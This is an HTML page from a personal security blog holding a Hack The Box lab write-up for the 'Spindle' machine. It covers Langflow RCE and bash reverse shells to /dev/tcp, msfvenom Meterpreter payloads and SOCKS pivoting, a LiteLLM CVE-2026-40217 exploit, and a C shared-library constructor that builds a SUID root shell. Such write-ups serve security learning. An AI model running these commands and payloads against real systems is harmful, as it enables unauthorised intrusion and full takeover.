@@ -1,0 +1,372 @@
+<!DOCTYPE html>
+<html lang="en" class="dark scroll-smooth">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>HTB: Spindle — Writeup | 0xOGH</title>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet" />
+
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script>
+    tailwind.config = {
+      darkMode: 'class',
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'sans-serif'],
+            mono: ['JetBrains Mono', 'monospace']
+          }
+        }
+      }
+    };
+  </script>
+
+  <script src="https://cdn.jsdelivr.net/npm/marked/marked.min.js"></script>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/styles/atom-one-dark.min.css" />
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+
+  <link rel="stylesheet" href="../assets/css/style.css" />
+</head>
+<body class="antialiased selection:bg-emerald-500/30 selection:text-emerald-200 min-h-screen flex flex-col">
+
+  <!-- Image Lightbox Modal -->
+  <div id="image-lightbox" onclick="closeLightbox()" class="fixed inset-0 z-50 hidden bg-black/90 backdrop-blur-sm flex items-center justify-center p-4 cursor-zoom-out">
+    <img id="lightbox-img" src="" alt="Screenshot" class="max-w-full max-h-[92vh] rounded-xl border border-slate-700 shadow-2xl" />
+  </div>
+
+  <!-- Navigation Header -->
+  <header class="sticky top-0 z-40 border-b border-slate-800/80 bg-[#090d16]/85 backdrop-blur-md">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+      <div class="flex items-center justify-between h-16">
+        <a href="../index.html" class="flex items-center gap-2.5 group">
+          <div class="w-9 h-9 rounded-lg bg-emerald-500/10 border border-emerald-500/30 flex items-center justify-center text-emerald-400 font-mono font-bold group-hover:bg-emerald-500/20 transition">
+            &gt;_
+          </div>
+          <div>
+            <span class="font-mono font-bold text-slate-100 tracking-tight text-base sm:text-lg">0xOGH</span>
+            <span class="hidden md:inline-block text-xs font-mono text-emerald-400 ml-2 px-2 py-0.5 rounded-full bg-emerald-500/10 border border-emerald-500/20">
+              root@0xOGH:~#
+            </span>
+          </div>
+        </a>
+
+        <nav class="hidden md:flex items-center gap-6 text-sm font-medium text-slate-300">
+          <a href="../index.html#skills" class="hover:text-emerald-400 transition">Skills &amp; Arsenal</a>
+          <a href="../index.html#experience" class="hover:text-emerald-400 transition">Experience</a>
+          <a href="../writeups.html" class="text-emerald-400 font-semibold transition flex items-center gap-1.5">
+            Writeups
+            <span id="nav-writeup-count" class="text-[11px] font-mono px-1.5 py-0.2 bg-emerald-500/15 text-emerald-400 border border-emerald-500/30 rounded-md">0</span>
+          </a>
+          <a href="../index.html#blog" class="hover:text-cyan-400 transition flex items-center gap-1.5">
+            Blog &amp; Research
+            <span id="nav-blog-count" class="text-[11px] font-mono px-1.5 py-0.2 bg-slate-800 text-cyan-400 rounded-md">0</span>
+          </a>
+          <a href="../index.html#contact" class="hover:text-emerald-400 transition">Contact</a>
+        </nav>
+
+        <button id="mobile-menu-btn" onclick="toggleMobileMenu()" class="md:hidden p-2 rounded-lg text-slate-300 hover:bg-slate-800 border border-slate-800" aria-label="Toggle Menu">
+          <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 6h16M4 12h16M4 18h16"/></svg>
+        </button>
+      </div>
+
+      <div id="mobile-menu" class="hidden md:hidden pb-4 pt-2 border-t border-slate-800/80 space-y-2">
+        <a href="../index.html#skills" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Skills &amp; Arsenal</a>
+        <a href="../index.html#experience" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Experience</a>
+        <a href="../writeups.html" class="block px-3 py-2 rounded-lg text-sm text-emerald-400 font-semibold bg-slate-900">CTF &amp; Lab Writeups</a>
+        <a href="../index.html#blog" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Security Blog</a>
+        <a href="../index.html#contact" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Contact &amp; Socials</a>
+      </div>
+    </div>
+  </header>
+
+  <main class="flex-1 py-10 sm:py-14">
+    <div class="max-w-4xl mx-auto px-4 sm:px-6 lg:px-8">
+
+      <div class="mb-6 flex items-center justify-between">
+        <a href="../writeups.html" class="inline-flex items-center gap-2 text-xs font-mono text-slate-400 hover:text-emerald-400 transition">
+          <span>&larr; Back to All Writeups</span>
+        </a>
+        <span class="text-xs font-mono text-slate-500">Click any screenshot to zoom</span>
+      </div>
+
+      <article class="rounded-2xl bg-[#0f172a]/90 border border-slate-800 shadow-2xl overflow-hidden">
+        <div class="px-6 sm:px-10 pt-8 pb-6 border-b border-slate-800/80 bg-slate-900/40">
+          <div class="flex flex-wrap items-center gap-2.5 mb-4">
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono font-semibold bg-lime-500/10 text-lime-400 border border-lime-500/30">
+              Hack The Box
+            </span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono font-semibold bg-slate-800 text-emerald-400">
+              ● Easy
+            </span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-cyan-400 border border-slate-800">
+              Linux
+            </span>
+          </div>
+
+          <h1 class="text-2xl sm:text-4xl font-extrabold text-white leading-tight">
+            Spindle &ndash; (HackTheBox)
+          </h1>
+
+          <div class="flex flex-wrap items-center gap-3 mt-4 text-xs font-mono text-slate-400">
+            <span>2026-12-25</span>
+            <span>•</span>
+            <span>11 min read</span>
+            <span>•</span>
+            <span>Author: 0xOGH</span>
+          </div>
+
+          <div class="flex flex-wrap gap-2 mt-4">
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#Linux</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#Langflow-RCE</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#Meterpreter-Pivoting</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#CVE-2026-40217</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#LiteLLM</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#Shared-Library-PrivEsc</span>
+          </div>
+        </div>
+
+        <div id="article-content" class="px-6 sm:px-10 py-8 markdown-body"></div>
+      </article>
+
+      <div class="mt-8 flex items-center justify-between">
+        <a href="../writeups.html" class="px-4 py-2.5 rounded-xl text-xs font-mono bg-slate-900 border border-slate-800 text-slate-300 hover:border-emerald-500/50 hover:text-emerald-400 transition">
+          &larr; All Writeups
+        </a>
+        <a href="#top" onclick="window.scrollTo({top:0,behavior:'smooth'});return false;" class="px-4 py-2.5 rounded-xl text-xs font-mono bg-slate-900 border border-slate-800 text-slate-300 hover:border-cyan-500/50 hover:text-cyan-400 transition">
+          &uarr; Back to Top
+        </a>
+      </div>
+    </div>
+  </main>
+
+  <footer class="border-t border-slate-800/80 py-8 bg-[#070a11]">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 flex flex-col sm:flex-row items-center justify-between gap-4 text-xs text-slate-500 font-mono">
+      <div>&copy; <span id="year"></span> 0xOGH. Built for Offensive Security &amp; Research.</div>
+      <a href="../writeups.html" class="hover:text-emerald-400 transition">Writeups Archive</a>
+    </div>
+  </footer>
+
+  <script type="text/markdown" id="post-markdown">
+![Spindle Machine Banner](spindle/img-01.png)
+
+Hello again! Let's solve another machine from Hack The Box.
+
+In this walkthrough, we will explore **Spindle**, a Linux machine that introduces several interesting techniques and challenges. We will start with initial reconnaissance and service enumeration, then investigate the exposed web application to discover a way into the system. Finally, we will explore the internal environment and work through the privilege escalation process to obtain the root flag.
+
+## 1. Reconnaissance & Initial Enumeration
+
+Let's start with Nmap to identify the open ports and running services on the target machine.
+
+After scanning, I discovered two open ports:
+- `22/tcp` — SSH
+- `80/tcp` — HTTP
+
+```bash
+nmap -sV -sC -Pn <machine-ip>
+```
+
+![Nmap scan results](spindle/img-02.png)
+
+Let's investigate the web service running on port `80`. First, I added the target domain (`spindle.htb`) to my `/etc/hosts` file and opened it in the browser to explore the website.
+
+## 2. Initial Access — Langflow RCE
+
+During my investigation, I identified the software and its version (`1.10.0`). After researching it, I discovered that this version is affected by a known CVE that could potentially lead to **Remote Code Execution (RCE)**.
+
+![Spindle web application on port 80](spindle/img-03.png)
+
+- Exploit-DB Reference: [https://www.exploit-db.com/exploits/52675](https://www.exploit-db.com/exploits/52675)
+
+After identifying the vulnerability, I downloaded the available Proof of Concept (PoC) to test whether the target was actually vulnerable. I started with a simple command to verify code execution. The test was successful, confirming that the application was vulnerable to the identified CVE and that we could achieve **Remote Code Execution (RCE)**.
+
+```bash
+python3 52675.py -u http://spindle.htb -c 'id'
+```
+
+![Confirming RCE with id command](spindle/img-04.png)
+
+With code execution confirmed, we can now move forward and work on getting an initial shell on the target machine:
+
+```bash
+python3 52675.py -u http://spindle.htb -c 'bash -c "bash -i >& /dev/tcp/<your-ip>/<your-port> 0>&1"'
+```
+
+<div class="img-grid">
+  <img src="spindle/img-06.png" alt="Sending reverse shell payload" />
+  <img src="spindle/img-05.png" alt="Netcat listener receiving initial shell" />
+</div>
+
+## 3. Internal Enumeration & Metasploit Pivoting
+
+After obtaining command execution, I used **LinPEAS** to gather more information about the target and identify potential privilege escalation paths.
+
+During the enumeration, I discovered two additional services running locally on the target:
+- **Port `4000`**: A web service.
+- **Port `11434`**: Another service running locally.
+
+Since these services were not directly accessible from my machine, I decided to use **Metasploit's port forwarding** feature to forward the remote ports to my local machine.
+
+```bash
+curl -o linpeas.sh http://<your-ip>:<your-port>/linpeas.sh
+```
+
+![Downloading and running LinPEAS](spindle/img-07.png)
+
+I used **MSFvenom** to generate a Linux reverse shell payload in ELF format. After generating the payload, I transferred it to the target machine and executed it to establish a reverse connection back to my attacking machine.
+
+```bash
+msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=<YOUR-IP> LPORT=<YOUR-PORT> -f elf -o shell.elf
+```
+
+![Generating shell.elf with msfvenom](spindle/img-08.png)
+
+After generating the ELF payload, I uploaded it to the target machine via a Python HTTP server and gave it execution permissions.
+
+![Uploading shell.elf to target](spindle/img-09.png)
+
+On my attacking machine, I started Metasploit and configured the `multi/handler` module to listen for the incoming reverse connection. The connection was successfully established, and I received a **Meterpreter session** on my machine.
+
+<div class="img-grid">
+  <img src="spindle/img-11.png" alt="Executing shell.elf on target" />
+  <img src="spindle/img-10.png" alt="Meterpreter session opened" />
+</div>
+
+Now that we have a stable Meterpreter session, we can move forward with local port forwarding to investigate the internal services.
+
+### Setting Up SOCKS Proxy
+
+First, I pressed `CTRL + Z` to send the Meterpreter session to the background without closing it. Next, I used Metasploit's `auxiliary/server/socks_proxy` module, configured the required options (`SRVPORT 9050`, `version 4a`), and started the SOCKS proxy.
+
+<div class="img-grid">
+  <img src="spindle/img-12.png" alt="SOCKS proxy module options" />
+  <img src="spindle/img-13.png" alt="Starting SOCKS proxy on port 9050" />
+</div>
+
+This allows us to route traffic through the compromised machine and interact with internal services from our attacking machine using tools such as Proxychains.
+
+### Configuring Network Routing & Port Forwarding
+
+First, I edited `/etc/proxychains.conf` and added the SOCKS proxy settings. Next, I used Metasploit's `post/multi/manage/autoroute` module to add a route to the target's internal network (`172.16.0.0/23`) through our active Meterpreter session.
+
+![Configuring autoroute in Metasploit](spindle/img-14.png)
+
+As a final step, I used Meterpreter's `portfwd` command to forward port `4000` from the target (`172.17.0.1`) to port `4000` on my local machine (`localhost`), allowing me to access `http://127.0.0.1:4000` directly in the browser.
+
+![Meterpreter portfwd setup](spindle/img-15.png)
+
+## 4. Lateral Movement — LiteLLM API RCE (CVE-2026-40217)
+
+After forwarding port `4000`, I accessed the internal web application and discovered that it was running **LiteLLM API (`1.83.3`)**. After researching this version, I found a CVE that leads to **Remote Code Execution (RCE)**:
+
+- PoC Repository: [https://github.com/learner202649/CVE-2026-40217-PoC](https://github.com/learner202649/CVE-2026-40217-PoC)
+
+![LiteLLM API on localhost:4000](spindle/img-16.png)
+
+To verify whether LiteLLM was vulnerable, I used the exploit with a simple `id` command and the `OPENAI_API_KEY` we previously discovered inside the container's environment variables (`env`).
+
+![Environment variable OPENAI_API_KEY](spindle/img-17.png)
+
+```bash
+python3 exploit.py --target http://localhost:4000 --key <api-key>
+```
+
+The API successfully returned the command output (`uid=1001(litellm)`), confirming that we had **Remote Code Execution (RCE)** through the LiteLLM API.
+
+![Confirming LiteLLM RCE](spindle/img-18.png)
+
+I started a Netcat listener on port `4445` on my attacking machine and executed the exploit again with a reverse shell payload:
+
+```bash
+python3 exploit.py --target http://localhost:4000 --key <api-key> --cmd 'bash -c "bash -i >& /dev/tcp/<your-ip>/<your-port> 0>&1"'
+```
+
+<div class="img-grid">
+  <img src="spindle/img-19.png" alt="Executing reverse shell via LiteLLM exploit" />
+  <img src="spindle/img-20.png" alt="Shell received as litellm user" />
+</div>
+
+We have now captured the **user flag**:
+
+![Capturing user.txt](spindle/img-21.png)
+
+## 5. Privilege Escalation — `spindle-model-loader` Custom Ops `.so` Injection
+
+Next, let's continue our enumeration and investigate possible privilege escalation paths to obtain root access. Earlier we discovered another service running on port `11434`.
+
+1. Inspecting `spindle-model-loader.path` revealed that the systemd unit watches `/var/lib/spindle/models/current/manifest.json` and triggers `spindle-model-loader.service` whenever changes are made to it:
+
+```bash
+systemctl cat spindle-model-loader.path
+```
+
+![Inspecting spindle-model-loader.path](spindle/img-22.png)
+
+2. Inspecting the Python script responsible for processing `manifest.json` showed that it reads `custom_ops` from the manifest and loads them via `opts.register_custom_ops_library(str(library))` as `.so` shared libraries:
+
+![Python loader inspecting custom_ops](spindle/img-23.png)
+
+3. Checking permissions confirmed that we had **write permissions** on `manifest.json`:
+
+![Inspecting manifest.json](spindle/img-24.png)
+
+Combining these findings gives us a clear privilege escalation path:
+1. Create a malicious shared library (`evil.so`).
+2. Modify `manifest.json` to include our custom library in `custom_ops`.
+3. Trigger the service by modifying the manifest file.
+4. The service loads our shared library while running with **root privileges**.
+5. The constructor compiles and sets SUID permissions on a binary (`priv`) to spawn a root shell.
+
+### Creating and Compiling `evil.so`
+
+```c
+cat > evil.c << 'EOF'
+#include <stdlib.h>
+#include <unistd.h>
+
+__attribute__((constructor))
+static void pwn(void) {
+    system("echo constructor-fired >> /tmp/debug.log 2>&1");
+    system(
+        "cat > /var/lib/spindle/models/current/priv.c << 'INNER'\n"
+        "#define _GNU_SOURCE\n"
+        "#include <unistd.h>\n"
+        "int main(void){ setresuid(0,0,0); setresgid(0,0,0); execl(\"/bin/bash\",\"bash\",NULL); return 0; }\n"
+        "INNER\n"
+    );
+    system("gcc -o /var/lib/spindle/models/current/priv /var/lib/spindle/models/current/priv.c >> /tmp/debug.log 2>&1 && echo compiled-ok >> /tmp/debug.log || echo compiled-FAIL >> /tmp/debug.log");
+    system("chmod 4755 /var/lib/spindle/models/current/priv 2>>/tmp/debug.log");
+    system("ls -la /var/lib/spindle/models/current/priv >> /tmp/debug.log 2>&1");
+}
+EOF
+```
+
+Now compile `evil.c` into the shared library `evil.so`:
+
+```bash
+gcc -shared -fPIC -o evil.so evil.c
+```
+
+![Compiling evil.so shared library](spindle/img-25.png)
+
+Once we add `"evil.so"` to `custom_ops` in `manifest.json`, the service triggers automatically, loads our library as root, and creates the SUID binary `./priv`. Executing `./priv` gives us a root shell!
+
+![Root shell via SUID binary priv](spindle/img-26.png)
+
+With root privileges confirmed, I navigated to `/root` and retrieved the **root flag**:
+
+![Root flag captured](spindle/img-27.png)
+
+![Happy Hacking](spindle/img-28.png)
+
+And that's it! We successfully compromised the **Spindle** machine, starting from Langflow RCE on an exposed web application, pivoting through Meterpreter SOCKS/port-forwarding to exploit CVE-2026-40217 on LiteLLM, and ending with root access via a privileged `spindle-model-loader` custom shared library injection.
+
+See you in the next Hack The Box machine. Happy Hacking!
+  </script>
+
+  <script src="../assets/js/data.js"></script>
+  <script src="../assets/js/main.js"></script>
+</body>
+</html>
